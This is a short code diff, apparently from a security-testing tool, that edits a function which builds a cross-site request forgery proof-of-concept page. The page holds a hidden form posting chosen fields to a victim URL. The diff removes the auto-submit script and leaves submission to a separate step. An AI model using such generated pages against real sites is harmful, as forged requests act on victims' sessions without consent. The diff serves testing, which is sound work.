@@ -103,7 +103,7 @@ def evaluate_cross_site_submit_request(*, url: str, method: str, resource_type: 
 
 
 def _csrf_poc_html(victim_url: str, method: str, fields: dict) -> str:
-    """The attacker page: a hidden form carrying `fields` to `victim_url`, auto-submitted."""
+    """The attacker page: a hidden form carrying `fields` to `victim_url`, submitted by cross_site_submit."""
     inputs_html = "".join(
         f'<input type="hidden" name="{html.escape(str(k), quote=True)}" '
         f'value="{html.escape(str(v), quote=True)}">'
@@ -112,7 +112,6 @@ def _csrf_poc_html(victim_url: str, method: str, fields: dict) -> str:
         "<!doctype html><html><body>"
         f'<form id="csrf-poc-form" action="{html.escape(victim_url, quote=True)}" '
         f'method="{method}">{inputs_html}</form>'
-        '<script>document.getElementById("csrf-poc-form").submit();</script>'
         "</body></html>")
 
 
